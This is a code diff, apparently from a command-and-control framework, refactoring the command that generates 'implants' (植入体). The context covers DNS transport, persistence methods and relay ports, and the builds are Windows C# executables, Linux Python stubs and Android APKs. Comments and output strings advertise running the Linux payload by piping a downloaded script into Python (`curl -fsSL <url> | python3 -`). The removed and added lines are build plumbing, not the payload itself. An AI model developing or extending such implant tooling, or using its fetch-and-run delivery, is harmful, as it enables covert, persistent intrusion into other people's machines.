@@ -33,7 +33,9 @@ def cmd_gen(args):
     if args.dns_domain:
         spec["dns_domain"] = args.dns_domain
     if args.relay_port: spec["relay_port"] = args.relay_port
-    from .cli_extra import apply_gen_extra; apply_gen_extra(spec, args)
+    from .cli_extra import apply_gen_extra, run_gen_build, _apply_reuse_build
+    apply_gen_extra(spec, args)
+    _apply_reuse_build(srv, spec, getattr(args, "reuse_build", ""))
     if args.resolver:
         spec["resolver"] = args.resolver
         spec["resolver_port"] = args.resolver_port
@@ -45,35 +47,7 @@ def cmd_gen(args):
         spec["persist_method"] = args.persist_method
     if getattr(args, "debug", False):
         spec["debug"] = True
-    if getattr(args, "lang", "cs") == "linux":
-        # Linux 轨：单 .py，内嵌 lzma zipapp + 自落盘 stub，
-        # 支持 `curl -fsSL <url> | python3 -` 直接管道执行。
-        from .linux_builder import build_linux
-        res = build_linux(srv, spec)
-    else:
-        # C# 原生轨：产物 40~50KB，目标机只需 .NET Framework（Win7 起预装）
-        from .cs_builder import build_cs
-        spec["icon"] = getattr(args, "icon", None) or ""
-        spec["console"] = bool(getattr(args, "console", False))
-        res = build_cs(srv, spec)
-    print("[+] 已生成: %s" % res["path"])
-    print("    大小: %d 字节 (%.2f MB)" % (res["size"], res["size"] / 1048576.0))
-    print("    sha256: %s" % res["sha256"])
-    print("    build_id: %s" % res["build_id"])
-    print("    传输/模式: %s / %s" % (res["transport"], res["mode"]))
-    if res.get("lang") == "cs":
-        print("    形态: C# 原生 exe（%d KB，目标机无需 Python，仅需 .NET Framework 4.0+）"
-              % (res["size"] // 1024))
-        print("    编译器: %s" % res.get("compiler", "csc.exe"))
-    elif res.get("lang") == "linux":
-        print("    形态: Linux 单 .py（%d KB，curl -fsSL <url> | python3 - 可跑）"
-              % (res["size"] // 1024))
-    elif res.get("lang") == "java":
-        print("    形态: Android APK（%d KB，minSdk 21 / Android 5.0+）"
-              % (res["size"] // 1024))
-        print("    包名: %s   桌面名: %s" % (res.get("pkg"), res.get("label")))
-    if args.relay_port:
-        print("    中继端口: %d（该植入体可作为父节点）" % args.relay_port)
+    run_gen_build(srv, spec, args)
     srv.store.close()
 
 
